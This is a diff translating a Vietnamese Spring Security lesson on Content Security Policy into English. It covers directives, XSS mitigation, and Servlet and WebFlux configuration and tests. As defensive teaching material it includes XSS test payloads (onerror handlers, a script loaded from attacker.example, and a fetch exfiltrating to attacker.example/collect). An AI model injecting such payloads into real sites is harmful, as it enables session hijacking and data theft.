@@ -1,35 +1,35 @@
-# CSP và vai trò giảm tác động của nội dung bị chèn
+# CSP and Its Role in Reducing the Impact of Injected Content
 
-> **Chương:** Chính sách nội dung CSP  
-> **Phạm vi:** Bảo vệ ứng dụng web bằng Spring Security ở cả Servlet và Reactive.
+> **Chapter:** Content Security Policy (CSP)  
+> **Scope:** Protecting web applications with Spring Security in both Servlet and Reactive stacks.
 
-## 1. Vì sao ứng dụng cần CSP?
+## 1. Why Does an Application Need CSP?
 
-Bài học thuộc mô-đun `SPRING_SECURITY_HTTP_PROTECTION`: áp dụng các lớp phòng vệ HTTP và trình duyệt trong Spring Security, từ CSRF, CORS, security headers, CSP, HSTS đến HTTP firewall và bảo vệ session. Ở đây, trọng tâm là **Content Security Policy (CSP)**: cách giảm khả năng thực thi và giới hạn tác hại của nội dung không đáng tin cậy bị chèn vào trang. Người học sẽ liên hệ cơ chế này với cấu hình cho Servlet và Reactive, thử các tình huống tấn công web và phân tích xung đột khi triển khai.
+This lesson belongs to the `SPRING_SECURITY_HTTP_PROTECTION` module: applying HTTP and browser defense layers in Spring Security, from CSRF, CORS, security headers, CSP, and HSTS to HTTP firewall and session protection. Here, the focus is **Content Security Policy (CSP)**: how to reduce the executability and limit the harm of untrusted content injected into a page. Learners will connect this mechanism to configurations for Servlet and Reactive, test web attack scenarios, and analyze conflicts during deployment.
 
-Hãy hình dung một trang tin hiển thị bình luận. Lập trình viên vô tình đưa chuỗi bình luận vào HTML mà không mã hóa ký tự đặc biệt:
+Imagine a news page displaying comments. A developer accidentally inserts a comment string into HTML without escaping special characters:
 
 ~~~html
-<!-- Minh họa một lỗi: dữ liệu bình luận được chèn thành HTML -->
+<!-- Illustrating a bug: comment data is injected as HTML -->
 <div class="comment">
-  <img src="khong-ton-tai" onerror="alert('XSS')">
+  <img src="non-existent" onerror="alert('XSS')">
 </div>
 ~~~
 
-Nếu trình duyệt coi nội dung này là markup và cho phép thực thi bộ xử lý sự kiện `onerror`, mã JavaScript do người gửi bình luận lựa chọn có thể chạy trong ngữ cảnh của website. Đây là một dạng **cross-site scripting (XSS)**. Một payload thực tế có thể thao tác giao diện, gửi yêu cầu dưới danh tính phiên đăng nhập, đọc dữ liệu mà JavaScript có quyền truy cập hoặc đánh lừa người dùng.
+If the browser treats this content as markup and allows the `onerror` event handler to execute, JavaScript code chosen by the commenter can run in the website's context. This is a form of **cross-site scripting (XSS)**. A real payload could manipulate the UI, send requests under the logged-in session's identity, read data accessible to JavaScript, or deceive users.
 
-Phòng thủ đầu tiên vẫn là xử lý dữ liệu đúng ngữ cảnh: mã hóa HTML khi xuất văn bản, tránh các API DOM không an toàn và làm sạch HTML nếu ứng dụng thực sự cho phép người dùng nhập HTML. Tuy nhiên, một lỗi có thể lọt qua hoặc phát sinh ở thư viện giao diện. **CSP là lớp phòng vệ bổ sung do trình duyệt thực thi**, nhằm giảm cơ hội biến lỗi chèn nội dung thành việc chạy script tùy ý và hạn chế một số đường tải tài nguyên, kết nối mạng hoặc gửi biểu mẫu.
+The first line of defense remains context-aware data handling: HTML-encoding when outputting text, avoiding unsafe DOM APIs, and sanitizing HTML if the application genuinely allows users to input HTML. However, a bug can slip through or originate in a UI library. **CSP is a supplementary defense layer enforced by the browser**, designed to reduce the chance of turning a content injection bug into arbitrary script execution and to restrict certain resource loading paths, network connections, or form submissions.
 
-Sau bài học, bạn cần giải thích được:
+After this lesson, you should be able to explain:
 
-1. CSP được gửi từ đâu và trình duyệt quyết định chặn hành vi như thế nào.
-2. Vì sao CSP có thể giảm tác động của XSS nhưng không sửa lỗi chèn dữ liệu gốc.
-3. Cách thiết lập chính sách cơ bản với Spring Security Servlet và WebFlux.
-4. Cách quan sát vi phạm, kiểm tra chính sách và nhận biết cấu hình quá rộng.
+1. Where CSP is sent from and how the browser decides to block an action.
+2. Why CSP can reduce the impact of XSS but does not fix the underlying data injection bug.
+3. How to configure a basic policy with Spring Security Servlet and WebFlux.
+4. How to observe violations, verify policies, and recognize overly broad configurations.
 
-## 2. Cơ chế: máy chủ công bố chính sách, trình duyệt thực thi
+## 2. Mechanism: Server Announces the Policy, Browser Enforces It
 
-Máy chủ có thể trả header HTTP `Content-Security-Policy` cùng tài liệu HTML:
+The server can return the `Content-Security-Policy` HTTP header alongside an HTML document:
 
 ~~~http
 HTTP/1.1 200 OK
@@ -37,106 +37,106 @@ Content-Type: text/html; charset=UTF-8
 Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'self'; form-action 'self'
 ~~~
 
-Các *directive* là quy tắc riêng cho từng loại hành vi. Trong ví dụ:
+*Directives* are individual rules for each type of behavior. In the example:
 
-- `default-src 'self'` đặt nguồn dự phòng là cùng origin đối với những loại tài nguyên có hỗ trợ fallback.
-- `script-src 'self'` chỉ cho phép tải script từ cùng origin; **không** tự động cho phép script nội tuyến, thuộc tính xử lý sự kiện như `onclick`/`onerror` hay `javascript:` URL.
-- `object-src 'none'` cấm nội dung plugin nhúng qua `object`/`embed`.
-- `base-uri 'self'` giới hạn URL của thẻ `<base>` để tránh thay đổi cách phân giải liên kết tương đối.
-- `form-action 'self'` giới hạn đích gửi form về cùng origin.
+- `default-src 'self'` sets the fallback source to the same origin for resource types that support fallback.
+- `script-src 'self'` only allows loading scripts from the same origin; it does **not** automatically allow inline scripts, event handler attributes like `onclick`/`onerror`, or `javascript:` URLs.
+- `object-src 'none'` forbids embedded plugin content via `object`/`embed`.
+- `base-uri 'self'` restricts the `<base>` tag's URL to avoid altering how relative links are resolved.
+- `form-action 'self'` restricts form submission targets to the same origin.
 
-`'self'` là **cùng origin** (scheme, host và port), không đồng nghĩa với mọi subdomain. `'none'` nghĩa là không có nguồn nào được phép. Các từ khóa CSP như `'self'`, `'none'`, `'unsafe-inline'` phải được đặt trong dấu nháy đơn bên trong giá trị header.
+`'self'` means **same origin** (scheme, host, and port), not all subdomains. `'none'` means no sources are allowed. CSP keywords such as `'self'`, `'none'`, and `'unsafe-inline'` must be enclosed in single quotes inside the header value.
 
-Luồng xử lý có thể hình dung như sau:
+The processing flow can be visualized as follows:
 
 ~~~mermaid
 flowchart TD
-    A[Trình duyệt nhận trang HTML và header CSP] --> B[Phân tích các directive]
-    B --> C[Trang yêu cầu chạy script hoặc tải tài nguyên]
-    C --> D{Hành vi phù hợp với CSP?}
-    D -- Có --> E[Trình duyệt cho phép theo các kiểm tra thông thường]
-    D -- Không --> F[Trình duyệt chặn hành vi]
-    F --> G[Thông báo vi phạm trong DevTools; gửi report nếu đã cấu hình]
+    A[Browser receives HTML page and CSP header] --> B[Parse directives]
+    B --> C[Page requests to run script or load resource]
+    C --> D{Does behavior comply with CSP?}
+    D -- Yes --> E[Browser allows it subject to standard checks]
+    D -- No --> F[Browser blocks behavior]
+    F --> G[Report violation in DevTools; send report if configured]
 ~~~
 
-**Ranh giới quan trọng:** CSP không xem xét dữ liệu đầu vào có “độc hại” hay không và không xóa phần HTML bị chèn. CSP quyết định các hành vi của trang có phù hợp với chính sách hay không. HTML giả mạo nút đăng nhập vẫn có thể xuất hiện, ngay cả khi script nội tuyến bị chặn.
+**Important boundary:** CSP does not inspect whether input data is "malicious" and does not remove injected HTML. CSP decides whether page behaviors conform to the policy. Injected HTML faking a login button can still appear, even when inline scripts are blocked.
 
-### Các directive thường liên quan đến nội dung bị chèn
+### Directives Commonly Related to Injected Content
 
-| Directive | Điều khiển | Vai trò phòng vệ |
+| Directive | Controls | Defensive Role |
 |---|---|---|
-| `script-src` | Nguồn và cách thực thi JavaScript | Giảm cơ hội thực thi script hoặc handler do kẻ tấn công chèn |
-| `script-src-attr` | JavaScript trong thuộc tính xử lý sự kiện | Tinh chỉnh quy tắc đối với `onclick`, `onerror`; khi không khai báo, trình duyệt dùng quy tắc fallback thích hợp |
-| `object-src` | `object`, `embed` và nội dung plugin | Thu hẹp các bề mặt nội dung chủ động cũ |
-| `base-uri` | Giá trị `<base href="...">` | Giảm rủi ro bẻ hướng URL tương đối trong tài liệu |
-| `connect-src` | Kết nối do script khởi tạo như `fetch`, XHR, WebSocket | Giới hạn các đích gửi/nhận dữ liệu qua API của script |
-| `img-src` | Nguồn ảnh | Hạn chế một đường tải tài nguyên ra ngoài, bao gồm ảnh chèn |
-| `form-action` | Đích submit biểu mẫu | Giảm khả năng gửi biểu mẫu tới domain ngoài ý muốn |
-| `frame-ancestors` | Nguồn được phép nhúng **trang hiện tại** vào frame | Hạn chế việc trang bị nhúng trái phép; hỗ trợ chống clickjacking |
-| `style-src` | Nguồn CSS và các kiểu nội tuyến theo fallback | Giới hạn stylesheet; có thể ảnh hưởng thư viện UI dùng inline style |
-| `default-src` | Giá trị dự phòng cho nhiều fetch directive | Giúp mặc định đóng hơn khi quên khai báo loại tài nguyên cụ thể |
+| `script-src` | Sources and execution methods for JavaScript | Reduces the chance of executing attacker-injected scripts or handlers |
+| `script-src-attr` | JavaScript in event handler attributes | Fine-tunes rules for `onclick`, `onerror`; when omitted, the browser uses the appropriate fallback rule |
+| `object-src` | `object`, `embed`, and plugin content | Narrows legacy active content surfaces |
+| `base-uri` | `<base href="...">` value | Reduces the risk of hijacking relative URLs in the document |
+| `connect-src` | Script-initiated connections such as `fetch`, XHR, WebSocket | Limits destinations for sending/receiving data via script APIs |
+| `img-src` | Image sources | Restricts one outbound resource-loading path, including injected images |
+| `form-action` | Form submission targets | Reduces the ability to submit forms to unintended domains |
+| `frame-ancestors` | Sources allowed to embed **the current page** in a frame | Restricts unauthorized framing of the page; helps prevent clickjacking |
+| `style-src` | CSS sources and inline styles via fallback | Limits stylesheets; may affect UI libraries using inline styles |
+| `default-src` | Fallback value for many fetch directives | Provides a more closed default when a specific resource type is omitted |
 
-Không phải directive nào cũng kế thừa `default-src`: đáng chú ý, **`form-action`, `frame-ancestors` và `base-uri` cần được cấu hình riêng**. Ngoài ra, `frame-ancestors` kiểm soát ai nhúng trang của bạn, còn `frame-src` kiểm soát các frame mà *trang của bạn* được tải.
+Not every directive inherits `default-src`: notably, **`form-action`, `frame-ancestors`, and `base-uri` must be configured explicitly**. In addition, `frame-ancestors` controls who embeds your page, whereas `frame-src` controls the frames that *your page* is allowed to load.
 
-## 3. CSP làm giảm tác động của nội dung bị chèn ra sao?
+## 3. How Does CSP Reduce the Impact of Injected Content?
 
-Xét chính sách:
+Consider the policy:
 
 ~~~http
 Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'none'; form-action 'self'; connect-src 'self'; img-src 'self'
 ~~~
 
-**Tình huống A — chèn mã thực thi nội tuyến.** Một bình luận chứa `<script>alert('XSS')</script>` hoặc thẻ ảnh với `onerror="alert('XSS')"`. Nếu nội dung bị chèn được trình duyệt phân tích như HTML có khả năng thực thi, `script-src 'self'` không cấp quyền cho JavaScript nội tuyến. Trình duyệt chặn phần thực thi và ghi vi phạm CSP. Việc script có chạy được trong một điểm chèn cụ thể còn phụ thuộc vào cách ứng dụng tạo DOM; CSP là một điều kiện chặn bổ sung.
+**Scenario A — injecting inline executable code.** A comment contains `<script>alert('XSS')</script>` or an image tag with `onerror="alert('XSS')"`. If the injected content is parsed by the browser as potentially executable HTML, `script-src 'self'` does not grant permission for inline JavaScript. The browser blocks execution and logs a CSP violation. Whether a script can run at a given injection point also depends on how the application constructs the DOM; CSP is an additional blocking condition.
 
-**Tình huống B — chèn script tải từ domain ngoài.** Một payload cố gắng thêm `<script src="https://attacker.example/payload.js"></script>`. Nguồn script này không cùng origin với ứng dụng, nên vi phạm `script-src 'self'`. Tuy vậy, một script đặt trên **chính origin được cho phép** có thể vẫn được tải. Vì vậy, chính sách chỉ dựa trên danh sách host không bảo vệ tuyệt đối khỏi XSS nếu chính origin có đường tải script không đáng tin cậy.
+**Scenario B — injecting a script loaded from an external domain.** A payload attempts to add `<script src="https://attacker.example/payload.js"></script>`. This script source is not on the same origin as the application, so it violates `script-src 'self'`. However, a script hosted on **the allowed origin itself** can still be loaded. Therefore, a policy based solely on a host allowlist does not provide absolute protection against XSS if the origin itself hosts untrusted script paths.
 
-**Tình huống C — gửi dữ liệu ra ngoài.** Nếu một đoạn script độc hại đã chạy được, `connect-src 'self'` có thể chặn `fetch`/XHR tới máy chủ ngoài; `form-action 'self'` và `img-src 'self'` giảm thêm các đường gửi dữ liệu qua form và tải ảnh. Đây là các giới hạn **theo từng cơ chế**: chúng không phải cam kết rằng mọi cách rò rỉ hoặc chuyển hướng đều bị ngăn.
+**Scenario C — exfiltrating data.** If a malicious script manages to run, `connect-src 'self'` can block `fetch`/XHR to external servers; `form-action 'self'` and `img-src 'self'` further reduce exfiltration paths via forms and image loads. These are **per-mechanism** restrictions: they are not a guarantee that every exfiltration or redirection method is prevented.
 
-**Tình huống D — chèn giao diện giả mạo.** Kẻ tấn công chèn một biểu mẫu trông như form đăng nhập. CSP không tự xóa biểu mẫu đó. `form-action 'self'` có thể chặn submit trực tiếp tới domain ngoài, nhưng không thể đảm bảo nội dung hiển thị là chính xác hoặc không lừa đảo. Ứng dụng vẫn phải xử lý nguồn HTML không đáng tin cậy.
+**Scenario D — injecting a spoofed UI.** An attacker injects a form that looks like a login form. CSP does not automatically remove that form. `form-action 'self'` can block direct submissions to an external domain, but cannot guarantee that the displayed content is accurate or non-phishing. The application still must handle untrusted HTML sources properly.
 
-Kết luận theo mô hình phòng vệ nhiều lớp:
+Summary under a defense-in-depth model:
 
-| Lớp bảo vệ | Giải quyết điều gì? | Không giải quyết điều gì? |
+| Defense Layer | What It Solves | What It Does Not Solve |
 |---|---|---|
-| Escape theo ngữ cảnh, template tự escape | Ngăn chuỗi dữ liệu bị diễn giải thành mã HTML/JS | Không tự bảo vệ mọi đường chèn khác hoặc plugin lỗi |
-| HTML sanitizer đáng tin cậy | Giới hạn markup khi sản phẩm cho nhập HTML | Không đảm bảo tuyệt đối trước mọi lỗi cấu hình hoặc trình duyệt |
-| CSP có `script-src` nghiêm ngặt | Giảm khả năng chạy JavaScript không được cấp phép | Không sửa DOM đã bị chèn, không thay thế chống XSS từ nguồn |
-| `connect-src`, `form-action`, `img-src` | Thu hẹp một số đường liên lạc với nguồn ngoài | Không chặn mọi đường điều hướng, rò rỉ hay hành vi script cùng origin |
-| Cookie `HttpOnly`/`Secure`/`SameSite`, CSRF protection | Giảm tác động của các nhóm tấn công khác lên phiên và yêu cầu HTTP | Không thay cho CSP hoặc xử lý XSS |
+| Context-aware escaping, auto-escaping templates | Prevents data strings from being interpreted as HTML/JS code | Does not automatically protect every other injection path or buggy plugin |
+| Trusted HTML sanitizer | Restricts markup when the product allows HTML input | Does not guarantee absolute safety against all config or browser bugs |
+| CSP with strict `script-src` | Reduces the ability to run unauthorized JavaScript | Does not fix an already injected DOM; does not replace source-level XSS prevention |
+| `connect-src`, `form-action`, `img-src` | Narrows certain communication paths to external sources | Does not block all navigation, leakage, or same-origin script behaviors |
+| `HttpOnly`/`Secure`/`SameSite` cookies, CSRF protection | Reduces the impact of other attack classes on sessions and HTTP requests | Does not replace CSP or XSS remediation |
 
-Ví dụ với Thymeleaf, khi hiển thị bình luận dạng văn bản, ưu tiên:
+For example, with Thymeleaf, when rendering plain-text comments, prefer:
 
 ~~~html
 <p th:text="${comment}"></p>
 ~~~
 
-Thymeleaf sẽ escape nội dung trong `th:text` theo ngữ cảnh HTML. Nếu đổi thành `th:utext` để đưa HTML không đáng tin cậy vào DOM, ứng dụng tạo thêm bề mặt chèn nội dung; việc đã bật CSP không làm lựa chọn này trở nên an toàn.
+Thymeleaf escapes the content in `th:text` for the HTML context. If changed to `th:utext` to insert untrusted HTML into the DOM, the application creates an additional content injection surface; having CSP enabled does not make this choice safe.
 
-## 4. Thiết kế chính sách khởi đầu hợp lý
+## 4. Designing a Sensible Starting Policy
 
-Với một ứng dụng demo phục vụ toàn bộ JavaScript, CSS và ảnh từ cùng origin, có thể bắt đầu bằng:
+For a demo application serving all JavaScript, CSS, and images from the same origin, you can start with:
 
 ~~~http
 Content-Security-Policy: default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self'; font-src 'self'; connect-src 'self'; object-src 'none'; base-uri 'self'; form-action 'self'; frame-ancestors 'none'
 ~~~
 
-Đây là **chính sách minh họa**, cần điều chỉnh theo tài nguyên thực tế. Nó không cho phép inline JavaScript hoặc inline CSS, chặn script và stylesheet từ CDN ngoài, đồng thời không cho trang khác nhúng ứng dụng vào frame. Nếu frontend dùng CDN, WebSocket, OAuth redirect, font ngoài, widget hoặc công cụ đo lường, phải phân tích từng yêu cầu để mở đúng directive tương ứng. Ví dụ, WebSocket có thể cần thêm endpoint `wss://...` vào `connect-src`.
+This is an **illustrative policy** that must be adjusted to actual resources. It disallows inline JavaScript and inline CSS, blocks scripts and stylesheets from external CDNs, and prevents other pages from embedding the application in a frame. If the frontend uses CDNs, WebSockets, OAuth redirects, external fonts, widgets, or analytics tools, each requirement must be analyzed to open only the corresponding directive. For instance, WebSockets may require adding a `wss://...` endpoint to `connect-src`.
 
-Một vài nguyên tắc khi mở rộng:
+A few principles when expanding:
 
-1. Bắt đầu với những nguồn thật sự dùng; ghi rõ origin và loại tài nguyên thay vì thêm `*` hoặc `https:` quá rộng.
-2. Tránh `'unsafe-inline'` trong `script-src`: cho phép script nội tuyến thông thường và làm mất một phần lớn giá trị chống XSS. Tránh `'unsafe-eval'` trừ khi đã hiểu rõ tác động.
-3. Tránh tự động cho phép `data:`/`blob:` trong `script-src`. Với `img-src`, `data:` đôi khi là nhu cầu hợp lệ, nhưng vẫn cần quyết định có chủ đích.
-4. Đặt `object-src 'none'` và `base-uri` phù hợp; không phụ thuộc vào `default-src` để bảo vệ chúng.
-5. Kiểm tra chính sách trên **response HTML thực tế**, kể cả các trang lỗi và trang đăng nhập do hệ thống phục vụ; CSP chỉ áp dụng khi trình duyệt nhận được chính sách thích hợp cho tài liệu đó.
+1. Start with only the sources actually used; specify exact origins and resource types rather than adding overly broad `*` or `https:`.
+2. Avoid `'unsafe-inline'` in `script-src`: it allows regular inline scripts and forfeits much of the anti-XSS value. Avoid `'unsafe-eval'` unless you fully understand its impact.
+3. Avoid automatically allowing `data:`/`blob:` in `script-src`. For `img-src`, `data:` is sometimes a legitimate need, though it should still be an intentional decision.
+4. Set `object-src 'none'` and an appropriate `base-uri`; do not rely on `default-src` to protect them.
+5. Verify the policy on **actual HTML responses**, including error pages and login pages served by the system; CSP only applies when the browser receives the appropriate policy for that document.
 
-Nếu ứng dụng còn cần inline script hợp lệ, ưu tiên chuyển sang file script tĩnh hoặc dùng **nonce/hash** có kiểm soát thay vì bật `'unsafe-inline'`:
+If the application still needs legitimate inline scripts, prefer moving them to static script files or using controlled **nonces/hashes** rather than enabling `'unsafe-inline'`:
 
-- **Nonce:** máy chủ tạo giá trị khó đoán mới cho **từng HTTP response**, đưa cùng giá trị vào `script-src 'nonce-...'` và thuộc tính `nonce` của những thẻ `script` tin cậy. Nonce không được hard-code hoặc tái sử dụng cố định. Với HTML được cache, phải đảm bảo header và nội dung trang chứa nonce khớp trong cùng response.
-- **Hash:** khai báo `'sha256-...'` cho chính xác nội dung của script nội tuyến ổn định. Chỉ một thay đổi nhỏ trong script cũng đòi hỏi tính lại hash.
-- **`'strict-dynamic'`:** kết hợp với nonce hoặc hash để những script đã được tin cậy có thể tải tiếp script trong các trình duyệt hỗ trợ. Tính năng này thay đổi cách áp dụng danh sách host; cần xem xét kỹ chuỗi tải script và kiểm thử trình duyệt đích.
+- **Nonce:** the server generates a new unpredictable value for **each HTTP response**, placing the same value in `script-src 'nonce-...'` and the `nonce` attribute of trusted `script` tags. Nonces must never be hard-coded or statically reused. For cached HTML, ensure the header and the page content containing the nonce match within the same response.
+- **Hash:** declare `'sha256-...'` for the exact content of a stable inline script. Even a minor change in the script requires recomputing the hash.
+- **`'strict-dynamic'`:** combined with a nonce or hash so that already-trusted scripts can load further scripts in supporting browsers. This feature changes how host allowlists apply; carefully review the script loading chain and test on target browsers.
 
-Ví dụ **chỉ minh họa mối liên hệ**, không dùng nonce trong ví dụ làm giá trị cố định ngoài thực tế:
+An example **only illustrating the relationship**—do not use the nonce in the example as a fixed value in production:
 
 ~~~http
 Content-Security-Policy: script-src 'nonce-r4nD0mV4luE6Cw9'; object-src 'none'; base-uri 'none'
@@ -148,18 +148,18 @@ Content-Security-Policy: script-src 'nonce-r4nD0mV4luE6Cw9'; object-src 'none'; 
 </script>
 ~~~
 
-Việc cấu hình `policyDirectives(...)` trong Spring Security **không tự tạo hoặc tự gắn nonce** cho HTML. Muốn dùng nonce cần thiết kế luồng tạo giá trị cho mỗi response, truyền giá trị cho bộ render template và đặt header nhất quán. Tránh cấu hình hai giá trị CSP chồng chéo mà không hiểu rằng trình duyệt sẽ thực thi từng chính sách đã nhận.
+Configuring `policyDirectives(...)` in Spring Security **does not automatically generate or attach a nonce** to HTML. To use nonces, you must design a flow that generates a value per response, passes it to the template renderer, and sets the header consistently. Avoid configuring two overlapping CSP values without understanding that the browser enforces every policy it receives.
 
-## 5. Cấu hình Spring Security cho Servlet
+## 5. Spring Security Configuration for Servlet
 
-Trong ứng dụng Spring MVC chạy trên Servlet stack, khai báo chính sách qua `SecurityFilterChain`. Ví dụ dưới đây phù hợp với cách viết cấu hình lambda DSL của các phiên bản Spring Security hiện đại:
+In a Spring MVC application running on the Servlet stack, declare the policy via `SecurityFilterChain`. The example below follows the lambda DSL style of modern Spring Security versions:
 
 ~~~java
 import org.springframework.context.annotation.Bean;
 import org.springframework.security.config.annotation.web.builders.HttpSecurity;
 import org.springframework.security.web.SecurityFilterChain;
 
-// Đặt trong lớp @Configuration phù hợp của ứng dụng.
+// Place inside the application's appropriate @Configuration class.
 @Bean
 SecurityFilterChain securityFilterChain(HttpSecurity http) throws Exception {
     http.headers(headers -> headers
@@ -182,24 +182,24 @@ SecurityFilterChain securityFilterChain(HttpSecurity http) throws Exception {
 }
 ~~~
 
-Spring Security có thể thiết lập một số security header mặc định, nhưng **không tự chọn CSP thay ứng dụng**, vì danh sách nguồn hợp lệ phụ thuộc vào giao diện và các tích hợp đang dùng. Sau khi thêm cấu hình, dùng công cụ Network của trình duyệt hoặc `curl` để xác nhận response của tài liệu HTML có header:
+Spring Security can set several default security headers, but it **does not choose a CSP on behalf of the application**, because the list of valid sources depends on the UI and active integrations. After adding the configuration, use the browser's Network tool or `curl` to confirm that the HTML document response includes the header:
 
 ~~~bash
 curl -I http://localhost:8080/
 ~~~
 
-Nếu `/` chuyển hướng, trả lỗi hoặc có proxy/CDN phía trước, hãy kiểm tra cả response của trang HTML cuối cùng mà trình duyệt thực sự render. Một header chỉ có ở response của API JSON sẽ không tự đặt chính sách cho trang HTML do một origin khác phục vụ.
+If `/` redirects, returns an error, or sits behind a proxy/CDN, check the response of the final HTML page that the browser actually renders as well. A header present only on a JSON API response will not set a policy for an HTML page served from a different origin.
 
-## 6. Cấu hình Spring Security cho Reactive (WebFlux)
+## 6. Spring Security Configuration for Reactive (WebFlux)
 
-Với WebFlux, áp dụng cùng ý tưởng thông qua `SecurityWebFilterChain` và `ServerHttpSecurity`:
+With WebFlux, apply the same idea via `SecurityWebFilterChain` and `ServerHttpSecurity`:
 
 ~~~java
 import org.springframework.context.annotation.Bean;
 import org.springframework.security.config.web.server.ServerHttpSecurity;
 import org.springframework.security.web.server.SecurityWebFilterChain;
 
-// Đặt trong lớp @Configuration phù hợp của ứng dụng WebFlux.
+// Place inside the WebFlux application's appropriate @Configuration class.
 @Bean
 SecurityWebFilterChain springSecurityFilterChain(ServerHttpSecurity http) {
     http.headers(headers -> headers
@@ -222,43 +222,43 @@ SecurityWebFilterChain springSecurityFilterChain(ServerHttpSecurity http) {
 }
 ~~~
 
-Khác biệt chính nằm ở API cấu hình security của Servlet và Reactive; **bên thực thi CSP vẫn là trình duyệt**. Khi frontend chạy trên domain riêng và chỉ gọi backend WebFlux qua API, CSP của tài liệu frontend cần được cấu hình ở nơi trả trang HTML (frontend server, reverse proxy hoặc CDN). CSP không phải cơ chế quyết định yêu cầu cross-origin có được backend chấp nhận hay không; trách nhiệm đó thuộc chính sách CORS.
+The main difference lies in the security configuration API between Servlet and Reactive; **the party enforcing CSP is still the browser**. When the frontend runs on a separate domain and only calls the WebFlux backend via APIs, the frontend document's CSP must be configured where the HTML page is served (frontend server, reverse proxy, or CDN). CSP is not the mechanism that decides whether a cross-origin request is accepted by the backend; that responsibility belongs to the CORS policy.
 
-## 7. Kiểm chứng bằng kịch bản tấn công và công cụ trình duyệt
+## 7. Verification with Attack Scenarios and Browser Tools
 
-Để đánh giá đúng, cần phân biệt **header đã được trả về** với **cơ chế chặn đã thực sự hoạt động**. Một quy trình có thể lặp lại:
+To evaluate properly, distinguish between **the header being returned** and **the blocking mechanism actually working**. A repeatable workflow:
 
-1. Mở trang HTML được phục vụ từ ứng dụng đã cấu hình. Trong Network, chọn request tài liệu và xác nhận `Content-Security-Policy` xuất hiện trong response header.
-2. Trong môi trường thực hành, tạo một điểm hiển thị HTML không đáng tin cậy có chủ đích. Thử chèn `<img src="x" onerror="alert('xss')">`. Với chính sách `script-src 'self'` và không có cấp phép nội tuyến phù hợp, handler này phải bị chặn.
-3. Xem Console hoặc tab Issues của DevTools: trình duyệt thường báo script nội tuyến bị từ chối theo directive `script-src`.
-4. Thử tải script từ origin ngoài và kiểm tra request hoặc thông báo vi phạm; sau đó thử tải script tĩnh từ chính origin để nhận thấy giới hạn của policy dựa trên host.
-5. Thử tải stylesheet, font hoặc ảnh mà ứng dụng thật sự cần. Nếu bị chặn, xác định directive nào gây lỗi và mở đúng nguồn cần thiết.
-6. Chuyển sang chính sách báo cáo trước khi áp dụng rộng ở hệ thống đang vận hành, theo dõi các vi phạm hợp lệ và triển khai dần chính sách chặn.
+1. Open an HTML page served from the configured application. In Network, select the document request and confirm `Content-Security-Policy` appears in the response headers.
+2. In a practice environment, intentionally create an untrusted HTML rendering point. Try injecting `<img src="x" onerror="alert('xss')">`. With `script-src 'self'` and no matching inline permission, this handler must be blocked.
+3. Inspect DevTools Console or the Issues tab: the browser typically reports that the inline script was refused under the `script-src` directive.
+4. Try loading a script from an external origin and inspect the request or violation message; then try loading a static script from the same origin to see the limits of a host-based policy.
+5. Try loading a stylesheet, font, or image that the application genuinely needs. If blocked, identify which directive caused the failure and open only the required source.
+6. Switch to a reporting policy before broad enforcement in a live system, monitor legitimate violations, and roll out the blocking policy gradually.
 
-Một bảng kỳ vọng khi dùng chính sách ở mục 4:
+An expected-results table when using the policy from Section 4:
 
-| Hành vi kiểm thử trong trang | Kết quả kỳ vọng | Lý do |
+| Test Behavior in Page | Expected Result | Reason |
 |---|---|---|
-| Chạy `onerror="alert(1)"` do nội dung chèn vào | Bị chặn | Không cho inline handler/script |
-| Nạp `https://attacker.example/x.js` | Bị chặn | Không thuộc `script-src 'self'` |
-| Nạp `/js/app.js` hợp lệ từ cùng origin | Có thể được phép | Phù hợp nguồn `'self'`, miễn không bị giới hạn bởi chính sách khác |
-| `fetch("https://attacker.example/collect")` từ script đã chạy | Bị chặn bởi CSP | `connect-src 'self'` |
-| Submit form sang `https://attacker.example/login` | Bị chặn bởi CSP | `form-action 'self'` |
-| Chèn đoạn HTML giả mạo nhưng không chạy JS | Vẫn có thể hiển thị | CSP không làm sạch DOM |
-| Trang ngoài nhúng trang hiện tại vào `iframe` | Bị chặn | `frame-ancestors 'none'` |
+| Executing `onerror="alert(1)"` from injected content | Blocked | Inline handlers/scripts are disallowed |
+| Loading `https://attacker.example/x.js` | Blocked | Not covered by `script-src 'self'` |
+| Loading legitimate `/js/app.js` from the same origin | Can be allowed | Matches `'self'` source, provided no other policy restricts it |
+| `fetch("https://attacker.example/collect")` from an already-running script | Blocked by CSP | `connect-src 'self'` |
+| Submitting a form to `https://attacker.example/login` | Blocked by CSP | `form-action 'self'` |
+| Injecting spoofed HTML without running JS | May still render | CSP does not sanitize the DOM |
+| External page embedding the current page in an `iframe` | Blocked | `frame-ancestors 'none'` |
 
-**Lưu ý về phương pháp thử:** các ví dụ payload chỉ dành cho môi trường học tập có quyền kiểm soát. Một script tự viết chạy trong Console DevTools có thể chịu điều kiện khác với script được chèn vào HTML, nên hãy xác định rõ điểm chèn và đường thực thi trước khi kết luận CSP đã chặn một lỗ hổng.
+**Note on testing methodology:** payload examples are strictly for controlled learning environments. A script you type directly in the DevTools Console may be subject to different conditions than a script injected into HTML, so clearly identify the injection point and execution path before concluding that CSP blocked a vulnerability.
 
-### Kiểm tra tự động header với Servlet
+### Automated Header Verification with Servlet
 
-Khi ứng dụng có route `/` dành cho kiểm thử, có thể dùng MockMvc xác nhận chính sách hiện diện:
+When the application has a `/` route for testing, MockMvc can confirm the policy is present:
 
 ~~~java
 import static org.hamcrest.Matchers.containsString;
 import static org.springframework.test.web.servlet.request.MockMvcRequestBuilders.get;
 import static org.springframework.test.web.servlet.result.MockMvcResultMatchers.header;
 
-// Trong một lớp test đã cấu hình MockMvc và Spring Security filters.
+// Inside a test class configured with MockMvc and Spring Security filters.
 mockMvc.perform(get("/"))
     .andExpect(header().string(
         "Content-Security-Policy",
@@ -266,10 +266,10 @@ mockMvc.perform(get("/"))
     ));
 ~~~
 
-### Kiểm tra tự động header với Reactive
+### Automated Header Verification with Reactive
 
 ~~~java
-// Trong một lớp test WebTestClient trỏ tới route HTML thực tế.
+// Inside a WebTestClient test class pointing to an actual HTML route.
 webTestClient.get()
     .uri("/")
     .exchange()
@@ -280,71 +280,71 @@ webTestClient.get()
     );
 ~~~
 
-Các test này xác nhận **tầng server trả header**, không thay thế kiểm thử trình duyệt đối với inline script, DOM XSS hoặc khả năng tương thích của ứng dụng.
+These tests verify **that the server layer returns the header**; they do not replace browser testing for inline scripts, DOM XSS, or application compatibility.
 
